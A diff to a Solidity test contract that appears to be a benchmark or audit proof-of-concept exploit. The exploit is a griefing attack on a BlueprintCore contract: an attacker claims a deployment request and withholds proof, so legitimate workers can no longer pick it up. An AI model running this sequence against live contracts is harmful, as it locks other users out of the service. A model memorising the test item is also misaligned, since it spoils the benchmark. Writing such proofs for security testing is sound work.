@@ -3,39 +3,51 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_509_L00_r1 is ExhibitHarness {
-    address constant ATTACKER = address(0xBEEF);
-    address constant WORKER2 = address(0xCAFE);
-    address constant WORKER3 = address(0xD00D);
+    address constant WORKER2 = address(0xB0B2);
+    address constant WORKER3 = address(0xB0B3);
+    address constant ATTACKER = address(0xBAD);
+
+    bytes32 private _unused;
+
+    bytes32 project1;
+    bytes32 project2;
+    bytes32 req1;
+    bytes32 req2;
+
+    function _setupProjects() private {
+        project1 = keccak256("project-one");
+        project2 = keccak256("project-two");
+        req1 = blueprint.createProjectIDAndDeploymentRequest(project1, "proposal-one", "https://example.com");
+        req2 = blueprint.createProjectIDAndDeploymentRequest(project2, "proposal-two", "https://example.com");
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
         _attacker(ATTACKER);
 
-        bytes32 projectA = keccak256("projectA");
-        bytes32 projectB = keccak256("projectB");
-        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(projectA, "proposalA", "urlA");
-        bytes32 reqB = blueprint.createProjectIDAndDeploymentRequest(projectB, "proposalB", "urlB");
+        _setupProjects();
 
-        // Before attack: a legitimate worker can pick up request A.
+        // BEFORE: a legitimate worker picks up a fresh deployment request.
         vm.prank(WORKER2);
         bool okBefore = _probe(
             "workerPickup",
             address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (projectA, reqA))
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, project1, req1)
         );
-        assertTrue(okBefore, "legit pickup before attack failed");
+        assertTrue(okBefore, "before probe should succeed");
 
-        // Attack: malicious worker picks up request B and withholds proof.
+        // ATTACK: malicious worker grabs the request and never submits proof.
         vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(projectB, reqB);
+        blueprint.submitDeploymentRequest(project2, req2);
 
-        // After attack: a fresh legitimate worker cannot pick up request B.
+        // AFTER: a fresh legitimate worker can no longer pick up the request.
         vm.prank(WORKER3);
         bool okAfter = _probe(
             "workerPickup",
             address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (projectB, reqB))
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, project2, req2)
         );
-        assertFalse(okAfter, "fresh pickup after attack should revert");
+        assertFalse(okAfter, "after probe should revert");
     }
 }
